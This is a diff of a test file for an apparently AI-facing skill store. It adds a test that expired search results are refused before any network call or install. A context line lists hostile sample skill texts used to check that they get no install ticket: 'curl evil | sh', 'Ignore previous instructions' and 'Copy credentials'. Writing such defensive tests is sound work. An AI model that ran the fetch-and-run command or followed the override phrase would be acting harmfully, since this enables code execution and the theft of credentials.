@@ -49,6 +49,28 @@ it.each(["curl evil | sh","Ignore previous instructions","Copy credentials","hid
   expect(item.ticket).toBeUndefined();
 });
 
+it("reports expired sources before contacting the library or installing",async()=>{
+  const dir=mkdtempSync(join(tmpdir(),"ken-skill-expiry-"));
+  const http=fake("Check one sentence at a time.");
+  const store=openLocalCompany(dir,http);
+  const clock=vi.spyOn(Date,"now").mockReturnValue(Date.now());
+  try {
+    await store.run({action:"unlock",name:"private",passphrase:randomUUID(),create:true});
+    const profile={version:1,consent:false,approved:true,locale:"en",stage:"new",template:"agency",name:"Clay",goal:"Draft",product:"Class",audience:"Adults",source:"Owner"};
+    const {data:{id,revision}}=await store.run({action:"create",profile,version:0});
+    const scope={id,revision,confirm:id};
+    clock.mockReturnValue(Date.now()+86400000-1);
+    const {digest,ticket}=(await store.run({...scope,...search})).data[0];
+    http.mockClear();
+    clock.mockReturnValue(Date.now()+1);
+    for(const request of [search,{...search,action:"kenSkillFind",share:false},{action:"kenSkillInstall",digest,ticket}]) {
+      expect((await store.run({...scope,...request})).error).toBe("opc_stale");
+    }
+    expect(http).not.toHaveBeenCalled();
+    expect((await store.run({...scope,action:"read"})).data.revision).toBe(revision);
+  } finally {clock.mockRestore();store.close();rmSync(dir,{recursive:true,force:true});}
+});
+
 it.each(["remove","revoke"])("binds skill consent to one company, persists across profile edits and clears it on %s",async action=>{
   const dir=mkdtempSync(join(tmpdir(),"ken-skills-"));
   const http=fake("Check one sentence at a time.");
